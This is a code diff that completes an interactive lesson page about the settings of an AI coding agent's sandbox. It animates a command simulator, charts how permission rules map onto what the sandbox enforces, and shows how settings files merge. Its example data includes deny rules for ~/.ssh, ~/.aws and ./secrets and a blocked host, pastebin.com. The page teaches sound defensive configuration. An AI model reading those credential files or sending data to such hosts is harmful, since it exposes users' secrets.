+  if (step.t === "line") { term.append(el("div", { class: "l " + step.cls }, step.text)); return; }
+  if (step.t === "prompt") {
+    const box = el("div", { class: "prompt" });
+    box.append(el("b", {}, step.title));
+    box.append(document.createTextNode("\n" + step.body));
+    term.append(box);
+    return;
+  }
+  const g = sim.nodes[step.at];
+  g.setAttribute("class", "st-node v-" + step.v);
+  const stat = g.querySelector(".stat");
+  stat.textContent = VI[step.v];
+  stat.setAttribute("class", "stat v-" + step.v);
+  const li = el("li");
+  li.append(el("span", { class: "vi v-" + step.v }, VI[step.v]));
+  li.append(el("strong", {}, STAGES[step.at].label + ": "));
+  li.append(document.createTextNode(step.note));
+  $("#trace").append(li);
+}
+function finish(cmd, steps) {
+  $("#moral").textContent = cmd.moral;
+  const keys = [...new Set(steps.flatMap(s => s.keys || []).concat(cmd.extra || []))];
+  const box = $("#decided");
+  box.append(document.createTextNode(keys.length ? "Decided by:" : "Decided by: the built-in defaults"));
+  keys.forEach(k => box.append(el("button", { class: "kc", "data-key": k, type: "button" }, k.replace(/^sandbox\./, ""))));
+  const section = $("#simulator");
+  section.dataset.keys = keys.length ? keys.join(",") : "sandbox.enabled";
+  if (currentSection === section) lightKeys(section.dataset.keys.split(","), section.dataset.name);
+}
+function moveToken(tl, from, to) {
+  if (to === "outside" && from !== "outside") {
+    const ex = STAGES.exclude;
+    if (from !== "exclude") tl.to(sim.token, { x: ex.x, y: ex.y, duration: .45, ease: "power2.inOut" });
+    tl.to(sim.token, { x: ex.x, y: LANE_Y, duration: .35, ease: "power1.in" });
+  }
+  const p = STAGES[to];
+  tl.to(sim.token, { x: p.x, y: p.y, duration: .5, ease: "power2.inOut" });
+}
+function play(animate) {
+  const cmd = COMMANDS.find(c => c.id === sim.current);
+  const ctx = { mode: $("#sim-mode").value, strict: $("#sim-strict").checked };
+  const steps = cmd.run(ctx);
+  if (sim.tl) sim.tl.kill();
+  resetStages();
+  $("#term").append(el("div", { class: "l cmd" }, cmd.cmd));
+  const hops = steps.filter(s => s.t === "hop");
+  if (!animate || !ANIMATE) {
+    steps.forEach(applyStep);
+    placeToken(STAGES[hops[hops.length - 1].at]);
+    finish(cmd, steps);
+    return;
+  }
+  placeToken(STAGES.claude);
+  const tl = gsap.timeline();
+  let at = "claude";
+  steps.forEach(step => {
+    if (step.t === "hop" && step.at !== at) { moveToken(tl, at, step.at); at = step.at; }
+    tl.call(() => applyStep(step));
+    if (step.t === "hop" && step.v === "block") tl.to(sim.token, { x: "+=5", duration: .06, repeat: 3, yoyo: true, ease: "none" });
+    tl.to({}, { duration: step.t === "hop" ? .28 : .14 });
+  });
+  tl.call(() => finish(cmd, steps));
+  sim.tl = tl;
+}
+function simulator() {
+  drawStages();
+  const list = $("#sim-list");
+  COMMANDS.forEach(c => {
+    const b = el("button", { class: "cmd-btn", type: "button", "aria-pressed": String(c.id === sim.current) }, c.cmd);
+    b.append(el("small", {}, c.group + " · " + c.hint));
+    b.addEventListener("click", () => {
+      sim.current = c.id;
+      $$(".cmd-btn", list).forEach(x => x.setAttribute("aria-pressed", String(x === b)));
+      play(true);
+    });
+    list.append(b);
+  });
+  $("#sim-mode").addEventListener("change", () => play(true));
+  $("#sim-strict").addEventListener("change", () => play(true));
+  play(false);
+}
+
+/* =====================================================================
+   Merge mapping (D3)
+   ===================================================================== */
+function drawMerge() {
+  if (!HAS_D3) return;
+  const sources = [
+    { id: "s1", kind: "perm", tag: "permissions.deny", text: "Read(./secrets/**)", to: "denyRead" },
+    { id: "s2", kind: "sbx", tag: "sandbox.filesystem.denyRead", text: "./secrets", to: "denyRead" },
+    { id: "s3", kind: "cred", tag: "sandbox.credentials.files", text: "~/.ssh, ~/.aws (deny)", to: "denyRead" },
+    { id: "s4", kind: "perm", tag: "permissions.deny", text: "Edit(./migrations/**)", to: "denyWrite" },
+    { id: "s5", kind: "sbx", tag: "sandbox.filesystem.denyWrite", text: "./migrations", to: "denyWrite" },
+    { id: "s6", kind: "sbx", tag: "sandbox.filesystem.allowWrite", text: "~/sandbox-lesson-allowed", to: "allowWrite" },
+    { id: "s7", kind: "sbx", tag: "sandbox.network.allowedDomains", text: "api.github.com, registry.npmjs.org, …", to: "allowedDomains" },
+    { id: "s8", kind: "sbx", tag: "sandbox.network.deniedDomains", text: "pastebin.com", to: "deniedDomains" },
+    { id: "s9", kind: "none", tag: "permissions.allow", text: "\"WebFetch\" (bare)", to: "none" }
+  ];
+  const targets = [
+    { id: "denyRead", tag: "OS enforces", text: "deny read" },
+    { id: "denyWrite", tag: "OS enforces", text: "deny write" },
+    { id: "allowWrite", tag: "OS enforces", text: "allow write" },
+    { id: "allowedDomains", tag: "proxy enforces", text: "allowed hosts" },
+    { id: "deniedDomains", tag: "proxy enforces", text: "denied hosts" },
+    { id: "none", tag: "", text: "no effect on the sandbox" }
+  ];
+  const ROW = 44, TOP = 56, SW = 290, TX = 470, TW = 230;
+  sources.forEach((s, i) => { s.y = TOP + i * ROW; });
+  targets.forEach((t, i) => { t.y = TOP + 8 + i * ((sources.length - 1) * ROW - 16) / (targets.length - 1); });
+  const H_ = TOP + sources.length * ROW;
+  const svg = d3.select("#merge-svg").attr("viewBox", `0 0 ${TX + TW + 10} ${H_}`);
+  svg.append("text").attr("class", "mg-col").attr("x", 0).attr("y", 20).text("What you write");
+  svg.append("text").attr("class", "mg-col").attr("x", TX).attr("y", 20).text("What the sandbox gets");
+  const byId = Object.fromEntries(targets.map(t => [t.id, t]));
+  const link = d3.linkHorizontal().x(d => d[0]).y(d => d[1]);
+  const links = svg.append("g").selectAll("path").data(sources).join("path")
+    .attr("class", d => "mg-link " + d.kind)
+    .attr("d", d => link({ source: [SW, d.y], target: [TX, byId[d.to].y] }));
+  const sNodes = svg.append("g").selectAll("g").data(sources).join("g").attr("class", "mg-node").attr("transform", d => `translate(0,${d.y - 17})`);
+  sNodes.append("rect").attr("width", SW).attr("height", 34).attr("rx", 7);
+  sNodes.append("text").attr("class", "tag").attr("x", 10).attr("y", 13).text(d => d.tag);
+  sNodes.append("text").attr("x", 10).attr("y", 27).text(d => d.text);
+  const tNodes = svg.append("g").selectAll("g").data(targets).join("g")
+    .attr("class", d => "mg-node" + (d.id === "none" ? "" : " target")).attr("transform", d => `translate(${TX},${d.y - 17})`);
+  tNodes.append("rect").attr("width", TW).attr("height", 34).attr("rx", 7);
+  tNodes.append("text").attr("class", "tag").attr("x", 10).attr("y", 13).text(d => d.tag);
+  tNodes.append("text").attr("x", 10).attr("y", 27).text(d => d.text);
+  const hot = pred => { svg.classed("hovering", true); links.classed("hot", pred); };
+  const cold = () => { svg.classed("hovering", false); links.classed("hot", false); };
+  sNodes.on("mouseenter focus", (e, d) => hot(x => x.id === d.id)).on("mouseleave blur", cold);
+  tNodes.on("mouseenter focus", (e, d) => hot(x => x.to === d.id)).on("mouseleave blur", cold);
+  links.on("mouseenter", (e, d) => hot(x => x.id === d.id)).on("mouseleave", cold);
+  if (ANIMATE) drawLinksWhenVisible(links.nodes());
+}
+function drawLinksWhenVisible(paths) {
+  const svg = $("#merge-svg");
+  const draw = () => paths.forEach((path, i) => {
+    const len = path.getTotalLength();
+    gsap.fromTo(path, { strokeDasharray: len, strokeDashoffset: len }, {
+      strokeDashoffset: 0, duration: 1, delay: i * .07, ease: "power2.out",
+      onComplete: () => { path.style.strokeDasharray = ""; path.style.strokeDashoffset = ""; }
+    });
+  });
+  if (!("IntersectionObserver" in window)) return;
+  const io = new IntersectionObserver(entries => {
+    if (entries.some(e => e.isIntersecting)) { io.disconnect(); draw(); }
+  }, { threshold: .4 });
+  io.observe(svg);
+}
+
+/* =====================================================================
+   Settings scopes and merge rules
+   ===================================================================== */
+const LAYERS = [
+  { id: "managed", rank: 1, name: "Managed settings", file: "managed-settings.json · set by your company", on: false,
+    s: { allowManagedDomainsOnly: true, allowedDomains: ["registry.npmjs.org"], allowUnsandboxedCommands: false } },
+  { id: "cli", rank: 2, name: "Command line", file: "claude --settings '{…}' · one session", on: false,
+    s: { deniedDomains: ["uploads.github.com"] } },
+  { id: "local", rank: 3, name: "Project local", file: ".claude/settings.local.json · you, this project", on: true,
+    s: { allowedDomains: ["example.com"] } },
+  { id: "project", rank: 4, name: "Shared project", file: ".claude/settings.json · this lesson, in git", on: true,
+    s: { allowedDomains: ["api.github.com", "registry.npmjs.org", "pypi.org", "files.pythonhosted.org"], deniedDomains: ["pastebin.com"], excludedCommands: ["docker compose *"], allowUnsandboxedCommands: false } },
+  { id: "user", rank: 5, name: "User", file: "~/.claude/settings.json · you, every project", on: true,
+    s: { allowedDomains: ["github.com"], excludedCommands: ["gh *"], allowUnsandboxedCommands: true } }
+];
+const TAG = { managed: "M", cli: "C", local: "L", project: "P", user: "U" };
+const isRepo = id => id === "project" || id === "local";
+
+function describeLayer(s) {
+  return Object.entries(s).map(([k, v]) => k + ": " + (Array.isArray(v) ? "[" + v.join(", ") + "]" : String(v))).join("\n");
+}
+function mergeLayers() {
+  const on = LAYERS.filter(l => l.on);
+  const managed = on.find(l => l.id === "managed");
+  const lockDomains = !!(managed && managed.s.allowManagedDomainsOnly);
+  const adminRequired = !!(managed && (managed.s.allowUnsandboxedCommands === false || lockDomains));
+  const notes = [];
+  const collect = (key, ignore) => on.flatMap(l => (l.s[key] || []).map(v => ({ v, src: l.id, ignored: ignore(l) })));
+  const allowed = collect("allowedDomains", l => (lockDomains && l.id !== "managed") || (adminRequired && isRepo(l.id)));
+  const denied = collect("deniedDomains", () => false);
+  const excluded = collect("excludedCommands", l => adminRequired && isRepo(l.id));
+  let unsandboxed = { v: true, src: "default" };
+  for (const l of on) { if (l.s.allowUnsandboxedCommands !== undefined) { unsandboxed = { v: l.s.allowUnsandboxedCommands, src: l.id }; break; } }
+  const strictFalse = on.find(l => !isRepo(l.id) && l.s.allowUnsandboxedCommands === false);
+  if (strictFalse) unsandboxed = { v: false, src: strictFalse.id };
+  notes.push("Lists merge: every active file adds its entries.");
+  if (lockDomains) notes.push("allowManagedDomainsOnly is on, so only managed hosts count. Everyone else's hosts are crossed out.");
+  if (adminRequired) notes.push("The sandbox is admin-required. Claude Code ignores loosening entries from repository files, like the project's excludedCommands. Your own user file still counts.");
+  notes.push(`allowUnsandboxedCommands is a single value: ${unsandboxed.v} comes from ${unsandboxed.src === "default" ? "the default" : LAYERS.find(l => l.id === unsandboxed.src).name}.`);
+  if (denied.length) notes.push("deniedDomains always merges from every file, so anyone can tighten the list.");
+  return { allowed, denied, excluded, unsandboxed, notes };
+}
+function renderScopes(flashKey) {
+  const list = $("#layers-list");
+  list.innerHTML = "";
+  LAYERS.forEach(l => {
+    const b = el("button", { class: "layer-row", type: "button", "aria-pressed": String(l.on) });
+    b.append(el("span", { class: "rank" }, String(l.rank)));
+    const body = el("span");
+    body.append(el("span", { class: "nm" }, l.name + (l.on ? "" : " · off")));
+    body.append(el("span", { class: "fl" }, l.file));
+    body.append(el("span", { class: "sets" }, describeLayer(l.s)));
+    body.lastChild.style.whiteSpace = "pre-wrap";
+    b.append(body);
+    b.addEventListener("click", () => { l.on = !l.on; renderScopes(l.id); });
+    list.append(b);
+  });
+  const m = mergeLayers();
+  const out = $("#merged");
+  out.innerHTML = "";
+  out.append(el("h3", {}, "What the session uses"));
+  const row = (key, items) => {
+    const r = el("div", { class: "mrow" });
+    r.append(el("span", { class: "k" }, key));
+    const chips = el("div", { class: "mchips" });
+    if (!items.length) chips.append(el("span", { class: "mchip ignored" }, "empty"));
+    items.forEach(it => {
+      const c = el("span", { class: "mchip" + (it.ignored ? " ignored" : "") + (flashKey === it.src ? " flash" : "") }, it.v);
+      c.append(el("sup", {}, TAG[it.src] || ""));
+      chips.append(c);
+    });
+    r.append(chips);
+    out.append(r);
+  };
+  row("network.allowedDomains", m.allowed);
+  row("network.deniedDomains", m.denied);
+  row("excludedCommands", m.excluded);
+  row("allowUnsandboxedCommands", [{ v: String(m.unsandboxed.v), src: m.unsandboxed.src }]);
+  const ul = el("ul", { class: "mnotes" });
+  m.notes.forEach(n => ul.append(el("li", {}, n)));
+  out.append(ul);
+  out.append(el("p", { class: "small", style: "color:var(--code-dim);margin:10px 0 0" }, "Letters show the source file: M managed, C command line, L local, P project, U user."));
+}
+
+/* ===================================================================== */
+function start() {
+  fatigue();
+  heroAnimation();
+  drawMap();
+  layers();
+  simulator();
+  drawMerge();
+  renderScopes();
+  inspect("sandbox.enabled", false);
+  watchSections();
+}
+start();
+})();
+</script>
+</body>
+</html>
